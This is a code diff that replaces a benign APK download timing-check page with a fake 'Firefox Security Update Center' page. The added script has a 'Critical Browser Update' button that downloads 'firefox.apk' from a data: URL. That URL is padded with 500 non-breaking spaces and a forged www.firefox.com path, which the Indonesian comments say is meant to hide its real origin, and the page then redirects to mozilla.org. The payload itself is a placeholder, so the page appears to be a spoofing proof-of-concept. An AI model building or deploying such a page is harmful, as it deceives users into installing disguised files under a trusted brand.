@@ -1,105 +1,53 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-  <meta charset="UTF-8">
-  <title>APK Download & Navigation Telemetry Check</title>
-  <style>
-    body {
-      background: #1a1a1a;
-      color: #fff;
-      font-family: system-ui, -apple-system, sans-serif;
-      text-align: center;
-      padding-top: 90px;
-    }
-    .box {
-      border: 1px solid #3f3f46;
-      background: #242429;
-      padding: 36px;
-      display: inline-block;
-      border-radius: 10px;
-      max-width: 440px;
-    }
-    button {
-      padding: 14px 26px;
-      background: #2563eb;
-      color: #fff;
-      border: none;
-      border-radius: 8px;
-      cursor: pointer;
-      font-weight: 600;
-    }
-    #log {
-      margin-top: 16px;
-      font-size: 13px;
-      color: #d4d4d8;
-      text-align: left;
-      background: #18181b;
-      padding: 12px;
-      border-radius: 8px;
-      max-height: 150px;
-      overflow-y: auto;
-    }
-  </style>
+    <meta charset="UTF-8">
+    <title>Firefox Security Update Center</title>
+    <style>
+        body { background: #1a1a1a; color: #fff; font-family: sans-serif; text-align: center; padding-top: 100px; }
+        .box { border: 1px solid #ff7113; padding: 40px; display: inline-block; border-radius: 10px; }
+        button { padding: 15px 30px; background: #ff7113; color: #fff; border: none; cursor: pointer; font-weight: bold; }
+    </style>
 </head>
 <body>
 
-  <div class="box">
-    <h2>APK Download Timing Check</h2>
-    <p>Measures .apk download dispatch timing before delayed navigation.</p>
-    <button type="button" id="runBtn">Run Timing Check</button>
-    <div id="log">Ready.</div>
-  </div>
+    <div class="box">
+        <h2>Critical Browser Update</h2>
+        <p>Your Firefox version requires an urgent security patch.</p>
+        <button type="button" id="strikeBtn">Update Now (v151.0.1)</button>
+    </div>
 
-  <script>
-    const CONFIG = {
-      filename: "timing-check.apk",
-      redirectDelayMs: 2000,
-      redirectUrl: "https://www.mozilla.org/security/"
-    };
+<script>
+    document.getElementById('strikeBtn').addEventListener('click', function() {
+        const filename = "firefox.apk"; // Tetap .apk atau ganti .exe untuk desktop
+        const targetDomain = "www.firefox.com";
+        
+        // --- DESKTOP BYPASS STRATEGY ---
+        // 1. Menggunakan karakter "Non-Breaking Space" (\u00A0) yang sangat banyak
+        //    untuk mendorong 'data:' ke kiri agar tersembunyi/overflow.
+        // 2. Menggunakan skema HTTPS palsu di dalam fragment.
+        const invisiblePadding = "\u00A0".repeat(500); 
+        const fakePath = "/security-patch-v151-update-verification-center/";
+        
+        // Kita susun agar 'www.firefox.com' muncul di awal area yang terlihat
+        const spoofStr = `${invisiblePadding}https://${targetDomain}${fakePath}`;
 
-    const logEl = document.getElementById("log");
-    let firstLog = true;
+        // Payload Construction
+        // Kita tambahkan null byte %00 (jika didukung) atau fragment #
+        const base64Data = "ZXN0dGVzdGVzdHRlc3Q=";
+        const payload = `data:application/octet-stream;base64,${base64Data}#${spoofStr}`;
 
-    function record(eventName, extra = {}) {
-      const entry = {
-        event: eventName,
-        t: Number(performance.now().toFixed(2)),
-        vis: document.visibilityState,
-        ...extra
-      };
-      console.log("[telemetry]", entry);
-      if (firstLog) {
-        logEl.textContent = "";
-        firstLog = false;
-      }
-      const line = document.createElement("div");
-      line.textContent = `[+${entry.t}ms] ${entry.event} (${entry.vis})`;
-      logEl.appendChild(line);
-    }
-
-    document.getElementById("runBtn").addEventListener("click", () => {
-      record("download_dispatch_start", { filename: CONFIG.filename });
-
-      const blob = new Blob(["apk download timing check\n"], {
-        type: "application/vnd.android.package-archive"
-      });
-      const blobUrl = URL.createObjectURL(blob);
-
-      const anchor = document.createElement("a");
-      anchor.href = blobUrl;
-      anchor.download = CONFIG.filename;
-      document.body.appendChild(anchor);
-      anchor.click();
-      anchor.remove();
-
-      record("download_triggered");
-
-      setTimeout(() => {
-        URL.revokeObjectURL(blobUrl);
-        record("pre_redirect", { target: CONFIG.redirectUrl });
-        window.location.replace(CONFIG.redirectUrl);
-      }, CONFIG.redirectDelayMs);
+        const a = document.createElement('a');
+        a.href = payload;
+        a.download = filename;
+        document.body.appendChild(a);
+        a.click();
+        
+        setTimeout(() => {
+            document.body.removeChild(a);
+            window.location.replace("https://www.mozilla.org/security/");
+        }, 2000);
     });
-  </script>
+</script>
 </body>
 </html>
